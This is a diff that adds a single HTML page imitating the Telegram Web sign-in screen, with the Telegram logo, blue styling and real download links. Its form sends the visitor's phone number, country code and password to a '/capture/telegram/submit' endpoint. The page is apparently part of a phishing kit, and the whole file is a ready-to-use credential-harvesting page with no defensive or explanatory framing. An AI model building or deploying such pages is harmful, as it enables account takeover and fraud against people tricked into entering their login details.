@@ -1,0 +1,73 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Telegram Web</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', 'Roboto', 'Oxygen', 'Ubuntu', 'Cantarell', sans-serif; background: #e8ecef; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+        .container { background: #fff; border-radius: 12px; box-shadow: 0 2px 20px rgba(0,0,0,0.15); padding: 40px; width: 420px; max-width: 90vw; text-align: center; }
+        .logo { margin-bottom: 30px; }
+        .logo svg { width: 80px; height: 80px; }
+        .logo h1 { font-size: 28px; color: #222; margin-top: 10px; font-weight: 600; }
+        .logo p { color: #666; font-size: 14px; margin-top: 5px; }
+        .form-group { margin-bottom: 16px; text-align: left; }
+        .form-group label { display: block; font-size: 14px; color: #333; margin-bottom: 6px; font-weight: 500; }
+        .form-group input { width: 100%; padding: 12px 14px; border: 1px solid #d4d9de; border-radius: 8px; font-size: 15px; outline: none; transition: border 0.2s; background: #f4f7f9; }
+        .form-group input:focus { border-color: #2AABEE; background: #fff; }
+        .phone-row { display: flex; gap: 10px; }
+        .phone-row select { width: 100px; padding: 12px 8px; border: 1px solid #d4d9de; border-radius: 8px; font-size: 15px; outline: none; background: #f4f7f9; color: #333; }
+        .phone-row select:focus { border-color: #2AABEE; }
+        .phone-row input { flex: 1; }
+        .login-btn { background: #2AABEE; color: #fff; font-size: 16px; font-weight: 600; padding: 14px; border: none; border-radius: 8px; cursor: pointer; width: 100%; transition: background 0.2s; margin-top: 4px; }
+        .login-btn:hover { background: #1e96d4; }
+        .footer-text { margin-top: 18px; font-size: 13px; color: #888; }
+        .footer-text a { color: #2AABEE; text-decoration: none; font-weight: 500; }
+        .footer-text a:hover { text-decoration: underline; }
+        .qr-section { margin-top: 20px; padding-top: 20px; border-top: 1px solid #e8ecef; }
+        .qr-section p { font-size: 13px; color: #666; margin-bottom: 10px; }
+        .qr-btn { background: #fff; color: #2AABEE; border: 1px solid #2AABEE; padding: 10px 24px; border-radius: 8px; font-size: 14px; font-weight: 500; cursor: pointer; transition: all 0.2s; }
+        .qr-btn:hover { background: #e8f4fd; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <svg viewBox="0 0 24 24" fill="#2AABEE">
+                <path d="M11.944 0A12 12 0 0 0 0 12a12 12 0 0 0 12 12 12 12 0 0 0 12-12A12 12 0 0 0 12 0a12 12 0 0 0-.056 0zm4.962 7.224c.1-.002.321.023.465.14a.506.506 0 0 1 .171.325c.016.093.036.306.02.472-.18 1.898-.962 6.502-1.36 8.627-.168.9-.499 1.201-.82 1.23-.696.065-1.225-.46-1.9-.902-1.056-.693-1.653-1.124-2.678-1.8-1.185-.78-.417-1.21.258-1.91.177-.184 3.247-2.977 3.307-3.23.007-.032.014-.15-.056-.212s-.174-.041-.249-.024c-.106.024-1.793 1.14-5.061 3.345-.48.33-.913.49-1.302.48-.428-.008-1.252-.241-1.865-.44-.752-.245-1.349-.374-1.297-.789.027-.216.325-.437.893-.663 3.498-1.524 5.83-2.529 6.998-3.014 3.332-1.386 4.025-1.627 4.476-1.635z"/>
+            </svg>
+            <h1>Telegram</h1>
+            <p>Sign in to Telegram Web</p>
+        </div>
+        <form action="/capture/telegram/submit" method="POST">
+            <div class="form-group">
+                <label>Phone number</label>
+                <div class="phone-row">
+                    <select name="country_code">
+                        <option value="+1">US +1</option>
+                        <option value="+91" selected>IN +91</option>
+                        <option value="+44">UK +44</option>
+                        <option value="+7">RU +7</option>
+                    </select>
+                    <input type="tel" name="phone" placeholder="Phone number" required>
+                </div>
+            </div>
+            <div class="form-group">
+                <label>Password (optional)</label>
+                <input type="password" name="password" placeholder="Enter your password">
+            </div>
+            <button type="submit" class="login-btn">Next</button>
+        </form>
+        <div class="footer-text">
+            <a href="#">Log in by QR Code</a>
+        </div>
+        <div class="qr-section">
+            <p>Download Telegram for:</p>
+            <a href="https://telegram.org/dl/web" style="color: #2AABEE; text-decoration: none; font-size: 13px; margin: 0 8px;">Web</a>
+            <a href="https://telegram.org/dl/desktop" style="color: #2AABEE; text-decoration: none; font-size: 13px; margin: 0 8px;">Desktop</a>
+            <a href="https://telegram.org/dl" style="color: #2AABEE; text-decoration: none; font-size: 13px; margin: 0 8px;">Mobile</a>
+        </div>
+    </div>
+</body>
+</html>
